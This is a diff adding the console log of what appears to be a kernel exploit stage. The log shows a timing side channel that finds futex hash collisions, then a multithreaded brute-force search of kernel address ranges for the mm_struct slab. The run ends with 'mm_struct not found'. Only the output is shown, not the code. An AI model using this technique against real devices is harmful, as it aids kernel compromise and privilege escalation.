@@ -1,0 +1,25 @@
+[*] stage2_ks: cpus=8 mm_sz=960 order=3 collisions=4 hashsize=2048
+[33m[*] [0mparameters cpu (16) mm_struct sz (3c0) mm slab order (3) thread cnt (8) collisions (4) mte disabled
+[*] setup done in 0.00s
+[33m[*] [0mstart finding collisisons (threshold >= 250 ticks)
+[33m[*] [0mtarget    0000007d0befe0c8 (offset=c8)
+[33m[*] [0m  0000006d0c8660c8 (verified 3/3, 592 ticks)
+[33m[*] [0m  0000006d0cff90c8 (verified 3/3, 568 ticks)
+[33m[*] [0m  0000006d0e06d0c8 (verified 3/3, 573 ticks)
+[33m[*] [0mfound 3 collisisons
+[*] find_collisions done in 6.87s state=2
+[33m[*] [0mstart bruteforcing with 4 collisions:
+[33m[*] [0m  futex_addrs[0] = 0000007d0befe0c8
+[33m[*] [0m  futex_addrs[1] = 0000006d0c8660c8
+[33m[*] [0m  futex_addrs[2] = 0000006d0cff90c8
+[33m[*] [0m  futex_addrs[3] = 0000006d0e06d0c8
+[33m[*] [0m[  1] start finding mm_struct [ffffff8800000000-ffffff9000000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffffa000000000-ffffffa800000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffff9800000000-ffffffa000000000]
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff8800000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffffb800000000-ffffffc000000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff9000000000-ffffff9800000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffffa800000000-ffffffb000000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffffb000000000-ffffffb800000000]
+[*] bruteforce done in 1.49s
+[-] mm_struct not found
